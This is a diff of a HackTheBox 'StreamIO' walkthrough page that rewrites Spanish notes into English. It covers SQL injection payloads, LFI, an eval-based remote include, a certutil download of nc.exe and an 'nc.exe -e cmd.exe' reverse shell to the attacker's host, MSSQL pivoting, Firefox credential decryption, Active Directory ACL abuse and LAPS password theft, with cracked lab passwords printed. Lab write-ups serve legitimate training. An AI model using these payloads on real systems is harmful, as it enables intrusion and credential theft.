@@ -1,5 +1,7 @@
 ---
-hidden: true
+description: >-
+  StreamIO HackTheBox Medium Windows writeup covering AD enumeration, SQL
+  injection, LFI, RCE, MSSQL pivoting, credential recovery, ACL abuse, and LAPS.
 icon: microsoft
 ---
 
@@ -8,38 +10,49 @@ icon: microsoft
 {% embed url="https://app.hackthebox.com/machines/StreamIO" %}
 
 {% hint style="warning" %}
-Skills
+**Skills**
 
-*
+* Active Directory enumeration and Kerberos username discovery
+* UNION-based SQL injection and MD5 hash cracking
+* Local file inclusion, remote code execution, and MSSQL pivoting
+* Firefox credential recovery, Active Directory ACL abuse, and LAPS password retrieval
 {% endhint %}
 
-## Reconnaissance
+### Reconnaissance
 
-vamos a orgnaizar todo&#x20;
+#### Prepare the workspace
+
+Create a workspace for reconnaissance data, content, exploits, and scripts. Then verify connectivity to the target.
 
 ```bash
 mkt () {
 	mkdir -p nmap content exploits scripts
 }
 
+mkt
+
 ping -c 1 10.129.11.121
 ```
 
 <figure><img src="../../.gitbook/assets/image (2204).png" alt=""><figcaption></figcaption></figure>
 
-vamos con el scan de nmap
+#### Discover open ports
+
+Run a full TCP scan and save the results.
 
 ```bash
 nmap -p- --open -sS -n -Pn --min-rate 5000 -vvv 10.129.11.121 -oG allPorts
 ```
 
-hay todos estos puertos&#x20;
+The scan identifies the following open ports:
 
 > 53,80,88,135,139,389,443,445,464,593,636,3268,3269,5985,9389,49667,49677,49678,49709
 
 <figure><img src="../../.gitbook/assets/image (2205).png" alt=""><figcaption></figcaption></figure>
 
-vamos a escanear las version de los puertos
+#### Identify services and versions
+
+Scan the discovered ports to identify services and versions.
 
 ```bash
 nmap -sCV -p53,80,88,135,139,389,443,445,464,593,636,3268,3269,5985,9389,49667,49677,49678,49709 10.129.11.121 -oN targeted
@@ -47,26 +60,28 @@ nmap -sCV -p53,80,88,135,139,389,443,445,464,593,636,3268,3269,5985,9389,49667,4
 
 <figure><img src="../../.gitbook/assets/image (2206).png" alt=""><figcaption></figcaption></figure>
 
-vemos que el dominio es stresmIO watch.streamIO.htb lo ponemos en el etc hosts
+The scan identifies the `streamIO.htb` domain and the `watch.streamIO.htb` subdomain. Add both entries to `/etc/hosts`.
 
 ```bash
 echo '10.129.11.121 streamIO.htb watch.streamIO.htb' >> /etc/hosts 
 ```
 
-vamos a enumerar usauriso con kerbrute&#x20;
+#### Enumerate Kerberos usernames
+
+Use Kerbrute to enumerate valid domain accounts.
 
 ```bash
 kerbrute userenum --domain "streamIO.htb" --dc 10.129.11.121 /usr/share/seclists/Usernames/xato-net-10-million-usernames.txt
 ```
 
-y nos encuentra a&#x20;
+This identifies:
 
-* martin&#x20;
+* martin
 * administrator
 
 <figure><img src="../../.gitbook/assets/image (2207).png" alt=""><figcaption></figcaption></figure>
 
-en el dominio principal tenemos esto y podemos enumerar 4 usarios&#x20;
+The primary site exposes four additional usernames:
 
 ```bash
 barry
@@ -77,48 +92,50 @@ Johan
 
 <figure><img src="../../.gitbook/assets/image (2212).png" alt=""><figcaption></figcaption></figure>
 
-nos podemos crear una cuenta
+The application also allows user registration.
 
 <figure><img src="../../.gitbook/assets/image (2211).png" alt=""><figcaption></figcaption></figure>
 
-si hacemos fuzzing vemos que hay una carpeta admin
+#### Inspect web content
+
+Directory enumeration reveals an `/admin` directory.
 
 <figure><img src="../../.gitbook/assets/image (2213).png" alt=""><figcaption></figcaption></figure>
 
-pero admin pone forbidden&#x20;
+Direct access to `/admin` returns a forbidden response.
 
 <figure><img src="../../.gitbook/assets/image (2214).png" alt=""><figcaption></figcaption></figure>
 
-y si hacemos fuzzing a dmin&#x20;
+Enumerate PHP files within the protected directory.
 
 ```bash
 gobuster dir -w `fzf-wordlists` -u https://streamio.htb/admin/ -x php -t 100 -k
 ```
 
-VEMOS QUE Hay master.php
-
-y este nos pone "Only accessable through includes"
+This reveals `master.php`, which returns `Only accessable through includes`.
 
 <figure><img src="../../.gitbook/assets/image (2215).png" alt=""><figcaption></figcaption></figure>
 
-en el peurto 443 tenemos el subdominio watch stresamio.htb y  es php
+The HTTPS service also exposes the PHP-based `watch.streamio.htb` subdomain.
 
 <figure><img src="../../.gitbook/assets/image (2209).png" alt=""><figcaption></figcaption></figure>
 
-vamos a hacer fuzzing&#x20;
+Enumerate its content.
 
 ```bash
 gobuster dir -w `fzf-wordlists` -u https://watch.streamio.htb/ -x php,aspx,asp -t 100 -k
 ```
 
-y hay las paginas&#x20;
+The following resources are available:
 
 * search.php
 * index.php
 * blocked.php
 * static
 
-vemos que hay un campo de busqueda que si ponemos o intentamos inyecciones sql nos bloquea&#x20;
+### SQL injection discovery
+
+The search field blocks a basic SQL injection payload:
 
 ```bash
 q=' or 1=1-- 
@@ -126,13 +143,15 @@ q=' or 1=1--
 
 <figure><img src="../../.gitbook/assets/image (2210).png" alt=""><figcaption></figcaption></figure>
 
-peer otambien vemos que si ponemso esto el content lenght es mucho mayor y es vulm&#x20;
+However, the following payload produces a significantly larger response. This confirms an injectable parameter.
 
 ```bash
 q=' AND 1=1-- -
 ```
 
-vemos que con union podemos sqli
+### UNION-based SQL injection
+
+A `UNION SELECT` payload confirms that six columns are available.
 
 ```bash
 q=test ' union select 1,2,3,4,5,6-- -
@@ -140,17 +159,17 @@ q=test ' union select 1,2,3,4,5,6-- -
 
 <figure><img src="../../.gitbook/assets/image (2216).png" alt=""><figcaption></figcaption></figure>
 
-vamos a listar el nombre de las db
+Enumerate the database tables.
 
 ```bash
 q=test ' union select 1,table_name,3,4,5,6 from information_schema.tables-- -
 ```
 
-y vemos que hay movies y users
+The output includes the `movies` and `users` tables.
 
 <figure><img src="../../.gitbook/assets/image (2217).png" alt=""><figcaption></figcaption></figure>
 
-ahora vmaos a enumerar las columans
+Enumerate the `users` table columns.
 
 {% code overflow="wrap" %}
 ```bash
@@ -160,7 +179,7 @@ test ' union select 1,column_name,3,4,5,6 from information_schema.columns where 
 
 <figure><img src="../../.gitbook/assets/image (2218).png" alt=""><figcaption></figcaption></figure>
 
-y vamos a recuperar las columans username y password
+Extract the `username` and `password` columns.
 
 {% code overflow="wrap" %}
 ```bash
@@ -203,7 +222,9 @@ q=test ' union select 1,CONCAT(username, ':', password),3,4,5,6 from users-- -
 
 <figure><img src="../../.gitbook/assets/image (2219).png" alt=""><figcaption></figcaption></figure>
 
-y vamos a cracrear los hashes con john
+### Crack recovered hashes
+
+Use John the Ripper with the `rockyou.txt` wordlist.
 
 {% code overflow="wrap" %}
 ```bash
@@ -211,7 +232,7 @@ john --format=raw-md5 --wordlist=/usr/share/wordlists/rockyou.txt hash.txt
 ```
 {% endcode %}
 
-y tenemos todas estas passswords&#x20;
+The following passwords are recovered:
 
 > highschoolmusical (?)\
 > admin (?)\
@@ -229,17 +250,19 @@ y tenemos todas estas passswords&#x20;
 
 <figure><img src="../../.gitbook/assets/image (2220).png" alt=""><figcaption></figcaption></figure>
 
-vamos a hacer brute force y encontramos un 302 found&#x20;
+Credential testing identifies a successful login, indicated by an HTTP `302 Found` response:
 
-* username=yoshihide\&password=66boysandgirls..
+* `yoshihide` / `66boysandgirls..`
 
 <figure><img src="../../.gitbook/assets/image (2221).png" alt=""><figcaption></figcaption></figure>
 
-y en el panel de admin&#x20;
+These credentials provide access to the administration panel.
 
 <figure><img src="../../.gitbook/assets/image (2222).png" alt=""><figcaption></figcaption></figure>
 
-vamos a hacer fuz de parametros&#x20;
+### Parameter discovery
+
+Fuzz the authenticated administration page for hidden parameters.
 
 {% code overflow="wrap" %}
 ```bash
@@ -247,11 +270,13 @@ ffuf -w /usr/share/seclists/Discovery/Web-Content/burp-parameter-names.txt -u "h
 ```
 {% endcode %}
 
-y encontramos el parametro debug&#x20;
+This reveals the `debug` parameter.
 
 <figure><img src="../../.gitbook/assets/image (2223).png" alt=""><figcaption></figcaption></figure>
 
-en este parametro pomeos poner warappers y lleer archivos&#x20;
+### Local file inclusion
+
+The `debug` parameter accepts PHP wrappers and can read local files.
 
 {% code overflow="wrap" %}
 ```bash
@@ -263,14 +288,14 @@ php://filter/convert.base64-encode/resource=C:/Windows/System32/drivers/etc/host
 
 <figure><img src="../../.gitbook/assets/image (2225).png" alt=""><figcaption></figcaption></figure>
 
-en el index.php recuperamos un suaario y contraseña
+Reading `index.php` reveals database credentials:
 
 <figure><img src="../../.gitbook/assets/image (2226).png" alt=""><figcaption></figcaption></figure>
 
 * db\_admin
 * B1@hx31234567890
 
-evamos a recuperar el master.php
+Retrieve the `master.php` source code.
 
 {% code overflow="wrap" %}
 ```bash
@@ -278,7 +303,7 @@ evamos a recuperar el master.php
 ```
 {% endcode %}
 
-hay este contenido&#x20;
+The decoded source contains the following logic:
 
 {% code overflow="wrap" %}
 ```php
@@ -390,7 +415,7 @@ echo(" ---- ERROR ---- ");
 ```
 {% endcode %}
 
-y vemos qeue hace u nicnlude con eval
+The source evaluates the contents of a user-controlled `include` value:
 
 {% code overflow="wrap" %}
 ```bash
@@ -398,7 +423,7 @@ eval(file_get_contents($_POST['include']));
 ```
 {% endcode %}
 
-vamos a enciar esto por post
+This enables remote code execution when the supplied file is reachable from the target. Send a POST request that loads a test file from the attacker-controlled web server.
 
 {% code overflow="wrap" %}
 ```bash
@@ -413,11 +438,11 @@ include=http://10.10.15.2/testing
 ```
 {% endcode %}
 
-nos llega la peticion&#x20;
+The web server receives the request.
 
 <figure><img src="../../.gitbook/assets/image (2228).png" alt=""><figcaption></figcaption></figure>
 
-vamos a cargar un arcgivo php&#x20;
+Create a PHP file that runs `ipconfig` to confirm command execution.
 
 {% code overflow="wrap" %}
 ```php
@@ -425,7 +450,7 @@ system("ipconfig");
 ```
 {% endcode %}
 
-y cargmaos el arcgivo
+Load the file through the `include` parameter:
 
 {% code overflow="wrap" %}
 ```bash
@@ -433,11 +458,13 @@ include=http://10.10.15.2/cmd.php
 ```
 {% endcode %}
 
-y nos lo carga y el ip config sale reflejado&#x20;
+The response displays the `ipconfig` output, confirming remote code execution.
 
 <figure><img src="../../.gitbook/assets/image (2229).png" alt=""><figcaption></figcaption></figure>
 
-vamos a exeuctar una revershell vamos a subir el nc.exe&#x20;
+### Initial access and MSSQL pivot
+
+Upload `nc.exe` to obtain a reverse shell.
 
 {% code overflow="wrap" %}
 ```bash
@@ -445,9 +472,7 @@ cp /usr/share/seclists/Web-Shells/FuzzDB/nc.exe .
 ```
 {% endcode %}
 
-vamos a hacer que ecute este comando&#x20;
-
-vamos a coger una ruta donde podamos escribir en el sistema por exmeplo esta&#x20;
+Use a writable directory, such as:
 
 ```bash
 C:\Windows\System32\spool\drivers\color
@@ -461,7 +486,7 @@ system("certutil.exe -urlcache -split -f \"http://10.10.15.2:8000/nc.exe\" \"C:\
 ```
 {% endcode %}
 
-nos ponemos en escucha
+Start a web server to host the binary.
 
 {% code overflow="wrap" %}
 ```bash
@@ -469,11 +494,11 @@ python3 -m http.server 8000
 ```
 {% endcode %}
 
-lo recuepera el codigo php y llo pone en la ruta&#x20;
+The PHP payload downloads `nc.exe` to the writable directory.
 
 <figure><img src="../../.gitbook/assets/image (2231).png" alt=""><figcaption></figcaption></figure>
 
-y ahora nos hacmeos un codigo de revershell.php
+Create a second payload that starts a reverse shell.
 
 {% code overflow="wrap" %}
 ```bash
@@ -481,7 +506,7 @@ system("C:\\Windows\\System32\\spool\\drivers\\color\\nc.exe -e cmd.exe 10.10.15
 ```
 {% endcode %}
 
-nos ponemos en escucha
+Start a listener:
 
 {% code overflow="wrap" %}
 ```bash
@@ -489,11 +514,11 @@ nc -nvlp 4444
 ```
 {% endcode %}
 
-y tenemos acceso a la vm
+Loading the payload returns a shell on the target.
 
 <figure><img src="../../.gitbook/assets/image (2236).png" alt=""><figcaption></figcaption></figure>
 
-ahora vemos a verlos puertos internos del sistema&#x20;
+Pivot the local MSSQL service through Chisel.
 
 {% code overflow="wrap" %}
 ```bash
@@ -509,7 +534,7 @@ chisel server --port 9999 --reverse
 
 <figure><img src="../../.gitbook/assets/image (2237).png" alt=""><figcaption></figcaption></figure>
 
-y nos conectmaos&#x20;
+Connect to the forwarded MSSQL port with the recovered database credentials.
 
 {% code overflow="wrap" %}
 ```bash
@@ -519,7 +544,7 @@ mssqlclient.py db_admin@127.0.0.1 -p 11433
 
 <figure><img src="../../.gitbook/assets/image (2243).png" alt=""><figcaption></figcaption></figure>
 
-vamos a enumerar las db y veos que hay una de backup
+List the databases. The output includes `streamio_backup`.
 
 {% code overflow="wrap" %}
 ```bash
@@ -529,7 +554,7 @@ SELECT name FROM sys.databases;
 
 <figure><img src="../../.gitbook/assets/image (2245).png" alt=""><figcaption></figcaption></figure>
 
-nos conectamos y enumeraos los usuarios
+Select the backup database:
 
 {% code overflow="wrap" %}
 ```bash
@@ -537,7 +562,7 @@ use streamio_backup;
 ```
 {% endcode %}
 
-enumeramos las tablas
+Enumerate its tables:
 
 {% code overflow="wrap" %}
 ```bash
@@ -545,7 +570,7 @@ SELECT TABLE_SCHEMA, TABLE_NAME FROM INFORMATION_SCHEMA.TABLES;
 ```
 {% endcode %}
 
-y luego enumeramos el contenidod
+Query the users table to retrieve the stored hashes:
 
 > nikk37:389d14cb8e4e9b94b137deb1caf0612a\
 > yoshihide:b779ba15cedfd22a023c4d8bcf5f2332\
@@ -558,7 +583,7 @@ y luego enumeramos el contenidod
 
 <figure><img src="../../.gitbook/assets/image (2253).png" alt=""><figcaption></figcaption></figure>
 
-crackeamostodo con john&#x20;
+Crack the hashes with John the Ripper.
 
 {% code overflow="wrap" %}
 ```bash
@@ -568,13 +593,13 @@ john --format=raw-md5 --wordlist=/usr/share/wordlists/rockyou.txt hash
 
 <figure><img src="../../.gitbook/assets/image (2259).png" alt=""><figcaption></figcaption></figure>
 
-y nos enceuntra el usuario nikk37 con lacontraseña : get\_dem\_girls2@yahoo.com
+The `nikk37` hash resolves to `get_dem_girls2@yahoo.com`.
 
-y en lacaprtea users vemos que exsite
+The user profile exists on the target.
 
 <figure><img src="../../.gitbook/assets/image (2264).png" alt=""><figcaption></figcaption></figure>
 
-las credneciales son correctas y nos conectmaos como el y cosnegumos la flag de users.txt
+Validate the credentials, then connect over WinRM as `nikk37` to retrieve `user.txt`.
 
 {% code overflow="wrap" %}
 ```bash
@@ -586,11 +611,9 @@ evil-winrm -i 10.129.11.144 -u 'nikk37' -p 'get_dem_girls2@yahoo.com'
 
 <figure><img src="../../.gitbook/assets/image (2266).png" alt=""><figcaption></figcaption></figure>
 
+### Credential recovery
 
-
-lanzamos lean peas
-
-nos detecta esto Firefox stores encrypted passwords in logins.json and the decryption key in key4.db. This tool:
+Run WinPEAS to identify Firefox credential files. Firefox stores encrypted logins in `logins.json` and its decryption key in `key4.db`.
 
 {% code overflow="wrap" %}
 ```
@@ -601,11 +624,11 @@ Firefox credentials file exists at C:\Users\nikk37\AppData\Roaming\Mozilla\Firef
 
 <figure><img src="../../.gitbook/assets/image (2269).png" alt=""><figcaption></figcaption></figure>
 
-paradecrypr vamos a installar
+Use Firepwd to decrypt the recovered Firefox profile.
 
 {% embed url="https://github.com/lclevy/firepwd" %}
 
-y descargmaos todo el dossier y descriptamos&#x20;
+Download the profile directory and run:
 
 {% code overflow="wrap" %}
 ```bash
@@ -613,7 +636,7 @@ python3 firepwd.py -d /workspace/exploits/decrypt/Profiles/br53rxeg.default-rele
 ```
 {% endcode %}
 
-recuepramos las creds que te conectan a slack.streamio.htb
+The decrypted credentials provide access to `slack.streamio.htb`:
 
 > admin:JDg0dd1s@d0p3cr3@t0r\
 > nikk37:n1kk1sd0p3t00:)\
@@ -622,7 +645,7 @@ recuepramos las creds que te conectan a slack.streamio.htb
 
 <figure><img src="../../.gitbook/assets/image (2270).png" alt=""><figcaption></figcaption></figure>
 
-vamos a enumerar con nxc a ver si perftene a alguien esa contra&#x20;
+Test the recovered credentials against domain accounts.
 
 {% code overflow="wrap" %}
 ```bash
@@ -630,14 +653,16 @@ nxc smb 10.129.11.144 -u users_dc -p passwords_v2 --continue-on-success
 ```
 {% endcode %}
 
-y es de JDgodd
+The password belongs to `JDgodd`:
 
 * JDgodd
 * JDg0dd1s@d0p3cr3@t0r
 
 <figure><img src="../../.gitbook/assets/image (2271).png" alt=""><figcaption></figcaption></figure>
 
-vamos a hacer un bloddhound
+### Active Directory privilege escalation
+
+Collect Active Directory relationship data with BloodHound.
 
 {% code overflow="wrap" %}
 ```bash
@@ -645,9 +670,11 @@ bloodhound-python -u 'JDgodd' -p 'JDg0dd1s@d0p3cr3@t0r' -d streamio.htb -dc stre
 ```
 {% endcode %}
 
-vemos que nuestro usario tiene derecho a write owner el grupo core\_staff
+BloodHound shows that `JDgodd` has `WriteOwner` rights over the `CORE STAFF` group.
 
 <figure><img src="../../.gitbook/assets/image (2272).png" alt=""><figcaption></figcaption></figure>
+
+Take ownership of the group.
 
 {% code overflow="wrap" %}
 ```bash
@@ -657,11 +684,7 @@ owneredit.py -action write -new-owner 'JDgodd' -target 'CORE STAFF' 'streamio.ht
 
 <figure><img src="../../.gitbook/assets/image (2279).png" alt=""><figcaption></figcaption></figure>
 
-Modifying the rights
-
-To abuse ownership of a group object, you may grant yourself the AddMember permission.
-
-Impacket's dacledit can be used for that purpose (cf. "grant rights" reference for the link).
+Grant `JDgodd` full control over the group. This allows the account to add members.
 
 {% code overflow="wrap" %}
 ```bash
@@ -669,7 +692,7 @@ dacledit.py -action write -principal 'JDgodd' -rights FullControl -target 'CORE 
 ```
 {% endcode %}
 
-y nos añadimos al grupo&#x20;
+Add `JDgodd` to `CORE STAFF`.
 
 {% code overflow="wrap" %}
 ```bash
@@ -679,7 +702,7 @@ net rpc group addmem "CORE STAFF" "JDgodd" -U "streamio.htb"/"JDgodd"%"JDg0dd1s@
 
 <figure><img src="../../.gitbook/assets/image (2285).png" alt=""><figcaption></figcaption></figure>
 
-y vemos ahro a que pertenecemos a este grupo
+Confirm the updated group membership.
 
 {% code overflow="wrap" %}
 ```bash
@@ -689,11 +712,11 @@ net user JDgodd
 
 <figure><img src="../../.gitbook/assets/image (2286).png" alt=""><figcaption></figcaption></figure>
 
-vemos que este grupo puede read laps password
+`CORE STAFF` can read the LAPS password.
 
 <figure><img src="../../.gitbook/assets/image (2287).png" alt=""><figcaption></figcaption></figure>
 
-pour exploit&#x20;
+Retrieve the password with `pyLAPS`.
 
 {% embed url="https://www.thehacker.recipes/ad/movement/dacl/readlapspassword" %}
 
@@ -703,11 +726,13 @@ pyLAPS.py --action get -d "streamio.htb" -u "JDgodd" -p "JDg0dd1s@d0p3cr3@t0r" -
 ```
 {% endcode %}
 
-we recover the administrator password 'NR/v27+3&8h8w\['
+The command recovers the Administrator password:
+
+> `NR/v27+3&8h8w[`
 
 <figure><img src="../../.gitbook/assets/image (2288).png" alt=""><figcaption></figcaption></figure>
 
-y nos conecmos&#x20;
+Connect as `Administrator` over WinRM to retrieve `root.txt`.
 
 {% code overflow="wrap" %}
 ```bash
